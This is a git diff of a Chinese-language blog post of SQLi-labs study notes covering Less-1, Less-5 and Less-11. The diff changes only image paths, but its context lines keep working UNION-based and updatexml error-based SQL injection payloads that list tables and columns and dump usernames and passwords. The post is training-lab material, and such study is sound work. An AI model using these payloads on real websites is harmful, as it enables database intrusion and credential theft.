@@ -183,9 +183,9 @@ web任务.md 2025-09-22
 ?id=null' union select 1,2,,4--+
 ```
 
-发现只有三栏<br>![less-1](https://sleepdayandnight.github.io/image/less-1-1.png)
+发现只有三栏<br>![less-1](/images/posts/image/less-1-1.png)
 
-获取所有数据库名<br>?id=null’ union select 1,database(),3–+<br>![less-1](https://sleepdayandnight.github.io/image/less-1-2.png)
+获取所有数据库名<br>?id=null’ union select 1,database(),3–+<br>![less-1](/images/posts/image/less-1-2.png)
 
 获取所有表名
 
@@ -193,7 +193,7 @@ web任务.md 2025-09-22
 ?id=-1' union select 1,2,group_concat(table_name) from information_schema.tables where table_schema=database()--+
 ```
 
-![less-1](https://sleepdayandnight.github.io/image/less-1-3.png)
+![less-1](/images/posts/image/less-1-3.png)
 
 获取所有栏名
 
@@ -201,7 +201,7 @@ web任务.md 2025-09-22
 ?id=-1' union select 1,2,group_concat(column_name) from information_schema.columns where table_schema= 'security' and table_name='users'--+
 ```
 
-![less-1](https://sleepdayandnight.github.io/image/less-1-4.png)
+![less-1](/images/posts/image/less-1-4.png)
 
 破解
 
@@ -209,7 +209,7 @@ web任务.md 2025-09-22
 ?id=-1' union select 1,2,group_concat(id,username,password) from users--+
 ```
 
-![less-1](https://sleepdayandnight.github.io/image/less-1-5.png)
+![less-1](/images/posts/image/less-1-5.png)
 
 ## Less-5
 
@@ -225,7 +225,7 @@ Updatexml<br>UPDATEXML(XML_document, XPath_string, new_value)<br>由于子查询
 
 首先说明这是个字符型注入 （后续用id=1’–+可以确认）<br>说明这个网站的程序，直接将我的用户输入（id参数），未经过任何有效的过滤或安全处理，就拼接到了SQL语句中执行了。<br>于是考虑报错注入
 
-于是考虑输入我们的payload<br>![less-5](https://sleepdayandnight.github.io/image/less-5-0.png)
+于是考虑输入我们的payload<br>![less-5](/images/posts/image/less-5-0.png)
 
 Id=1’
 
@@ -239,7 +239,7 @@ Id=1’
 ?id=1' and updatexml(1, concat('~', (select table_name from information_schema.tables where table_schema='security' limit 0,1), '~'), 3)--+
 ```
 
-![less-5](https://sleepdayandnight.github.io/image/less-5-1.png)<br>![less-5](https://sleepdayandnight.github.io/image/less-5-2.png)<br>![less-5](https://sleepdayandnight.github.io/image/less-5-3.png)<br>![less-5](https://sleepdayandnight.github.io/image/less-5-4.png)
+![less-5](/images/posts/image/less-5-1.png)<br>![less-5](/images/posts/image/less-5-2.png)<br>![less-5](/images/posts/image/less-5-3.png)<br>![less-5](/images/posts/image/less-5-4.png)
 
 依次返回emils referers uagents users<br>很明显我们需要的是users
 
@@ -247,17 +247,17 @@ Id=1’
 ?id=1' and updatexml(1, concat('~', (select column_name from information_schema.columns where table_name='users' limit 0,1), '~'), 3)--+
 ```
 
-![less-5](https://sleepdayandnight.github.io/image/less-5-6.png)<br>![less-5](https://sleepdayandnight.github.io/image/less-5-7.png)<br>![less-5](https://sleepdayandnight.github.io/image/less-5-8.png)<br>USER,CURRENT_CONNECTIONS,TOTAL_CONNECTIONS,id,username,password
+![less-5](/images/posts/image/less-5-6.png)<br>![less-5](/images/posts/image/less-5-7.png)<br>![less-5](/images/posts/image/less-5-8.png)<br>USER,CURRENT_CONNECTIONS,TOTAL_CONNECTIONS,id,username,password
 
 ```bash
 ?id=1' and updatexml(1, concat('~', (select group_concat(id,username,password)from ‘users’), '~'), 3)--+
 ```
 
-![less-5](https://sleepdayandnight.github.io/image/WPS%E5%9B%BE%E7%89%87(1).png)<br>后续同理 不赘述了
+![less-5](/images/posts/image/WPS%E5%9B%BE%E7%89%87-%281%29.png)<br>后续同理 不赘述了
 
 ## less-11
 
-输入1’<br>![less-11](https://sleepdayandnight.github.io/image/less-11-1.png)<br>说明存在sql注入 且为字符型<br>对url进行修改 无反应，说明参数是通过post传递，可以考虑用burpsuit，但有输入框，直接注入也可以<br>用1’ union select 1,2#试探了一下 有回显位置<br>![less-11](https://sleepdayandnight.github.io/image/less-11-2.png)<br>到1’ union select 1,2,3#<br>![less-11](https://sleepdayandnight.github.io/image/less11-3.png)<br>说明只有两列<br>后续和less-1一样<br>![less-11](https://sleepdayandnight.github.io/image/less-11-4.png)
+输入1’<br>![less-11](/images/posts/image/less-11-1.png)<br>说明存在sql注入 且为字符型<br>对url进行修改 无反应，说明参数是通过post传递，可以考虑用burpsuit，但有输入框，直接注入也可以<br>用1’ union select 1,2#试探了一下 有回显位置<br>![less-11](/images/posts/image/less-11-2.png)<br>到1’ union select 1,2,3#<br>![less-11](/images/posts/image/less11-3.png)<br>说明只有两列<br>后续和less-1一样<br>![less-11](/images/posts/image/less-11-4.png)
 
 .marginalia-layout {
     display: grid;
